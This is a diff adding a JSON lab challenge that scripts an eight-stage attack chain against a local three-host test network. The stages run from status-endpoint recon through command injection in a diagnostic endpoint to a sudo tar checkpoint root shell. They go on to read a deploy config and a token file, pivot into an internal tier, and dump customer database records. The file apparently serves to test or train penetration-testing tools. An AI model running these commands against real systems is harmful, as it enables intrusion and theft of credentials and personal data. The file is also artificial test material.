@@ -1,0 +1,143 @@
+{
+  "id": "CH-LAB-MULTIHOST-5",
+  "name": "Northwind segmented lab: recon to loot across three hosts",
+  "carried": {
+    "edge": "http://127.0.0.1:8081"
+  },
+  "stages": [
+    {
+      "id": "s1-recon",
+      "name": "read the edge status endpoint",
+      "action": {
+        "tool": "infoleak",
+        "target": "${edge}",
+        "params": { "path": "/status" },
+        "rationale": "an unauthenticated status endpoint is the cheapest place a dmz host names the hosts behind it"
+      },
+      "proof": "[1-9][0-9]* of [0-9]+ info/status endpoint\\(s\\) disclose internal",
+      "gains": [
+        { "kind": "enumerate", "note": "the edge host named its internal peers" }
+      ]
+    },
+    {
+      "id": "s2-foothold",
+      "name": "execute a command through the diagnostic endpoint",
+      "requires": [{ "kind": "enumerate" }],
+      "action": {
+        "tool": "cmdexec",
+        "target": "${edge}/diag?host=127.0.0.1",
+        "params": { "command": "id" },
+        "rationale": "the index links a host-taking diagnostic; prove whether it shells out"
+      },
+      "proof": "uid=[0-9]+\\([A-Za-z0-9._-]+\\)",
+      "carries": [
+        { "name": "foothold_user", "pattern": "uid=[0-9]+\\(([A-Za-z0-9._-]+)\\)" }
+      ],
+      "gains": [
+        { "kind": "command_exec", "note": "command execution proven by captured output, not by a finding title" }
+      ]
+    },
+    {
+      "id": "s3-sudo-enum",
+      "name": "enumerate the sudo policy in that context",
+      "requires": [{ "kind": "command_exec" }],
+      "action": {
+        "tool": "cmdexec",
+        "target": "${edge}/diag?host=127.0.0.1",
+        "params": { "command": "sudo -l" },
+        "rationale": "ask the host which binaries this user may run as root, rather than guessing a known misconfiguration"
+      },
+      "proof": "NOPASSWD:[ \\t]*\\S+",
+      "carries": [
+        { "name": "sudo_bin", "pattern": "NOPASSWD:[ \\t]*(\\S+)" }
+      ]
+    },
+    {
+      "id": "s4-privesc",
+      "name": "escalate through the NOPASSWD binary the host disclosed",
+      "requires": [{ "kind": "command_exec" }],
+      "action": {
+        "tool": "cmdexec",
+        "target": "${edge}/diag?host=127.0.0.1",
+        "params": {
+          "command": "sudo ${sudo_bin} -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh"
+        },
+        "rationale": "the binary is carried out of s3, not written here: if the host had disclosed a different one this stage would use that one"
+      },
+      "proof": "uid=0\\(root\\)",
+      "gains": [
+        { "kind": "privileged_exec", "subject": "root", "note": "root shell proven by uid=0 in captured output" }
+      ]
+    },
+    {
+      "id": "s5-deploy-env",
+      "name": "read the deployment environment as root",
+      "requires": [{ "kind": "privileged_exec" }],
+      "action": {
+        "tool": "cmdexec",
+        "target": "${edge}/diag?host=127.0.0.1",
+        "params": { "command": "cat /opt/app/.deploy.env" },
+        "rationale": "the deploy config is where a host records what it talks to and where its secrets live"
+      },
+      "proof": "[A-Z_]+=\\S+",
+      "carries": [
+        { "name": "token_file", "pattern": "PIVOT_TOKEN_FILE=(\\S+)" },
+        { "name": "app_url", "pattern": "APP_INTERNAL_URL=(\\S+)" }
+      ]
+    },
+    {
+      "id": "s6-read-token",
+      "name": "read the boundary credential the deploy config pointed at",
+      "requires": [{ "kind": "privileged_exec" }],
+      "action": {
+        "tool": "cmdexec",
+        "target": "${edge}/diag?host=127.0.0.1",
+        "params": { "command": "cat ${token_file}" },
+        "rationale": "the path is carried out of s5; nothing here knows where the token lives"
+      },
+      "proof": "(?m)^[A-Za-z0-9_-]{16,}$",
+      "carries": [
+        { "name": "pivot_token", "pattern": "(?m)^([A-Za-z0-9_-]{16,})$" }
+      ],
+      "gains": [
+        { "kind": "file_read", "note": "a root-only file read and returned" }
+      ]
+    },
+    {
+      "id": "s7-lateral",
+      "name": "cross the segmentation boundary into the app tier",
+      "requires": [{ "kind": "privileged_exec" }],
+      "action": {
+        "tool": "httpfetch",
+        "target": "${app_url}",
+        "params": { "header.X-Pivot-Token": "${pivot_token}" },
+        "rationale": "the internal tier refuses anything without the boundary credential; spend the one s6 recovered"
+      },
+      "proof": "(?i)pass(word)?[ \\t]*=[ \\t]*\\S+",
+      "carries": [
+        { "name": "db_host", "pattern": "(?i)host[ \\t]*=[ \\t]*(\\S+)" },
+        { "name": "db_port", "pattern": "(?i)port[ \\t]*=[ \\t]*([0-9]+)" },
+        { "name": "db_user", "pattern": "(?i)user[ \\t]*=[ \\t]*(\\S+)" },
+        { "name": "db_pass", "pattern": "(?i)pass[ \\t]*=[ \\t]*(\\S+)" }
+      ],
+      "gains": [
+        { "kind": "network_pivot", "note": "reached a host that was unreachable from the operator's position" }
+      ]
+    },
+    {
+      "id": "s8-loot",
+      "name": "read the database tier with the app tier's own credentials",
+      "requires": [{ "kind": "network_pivot" }],
+      "action": {
+        "tool": "httpfetch",
+        "target": "http://${db_host}:${db_port}/dump?user=${db_user}&pass=${db_pass}",
+        "params": { "header.X-Pivot-Token": "${pivot_token}" },
+        "rationale": "every value in this target was carried out of a stage below it; none is written in this file"
+      },
+      "proof": "(?i)\"(ssn|card[_-]?last4|credit[_-]?card|email)\"[ \\t]*:",
+      "gains": [
+        { "kind": "db_read", "note": "customer records returned from the database tier" }
+      ]
+    }
+  ]
+}
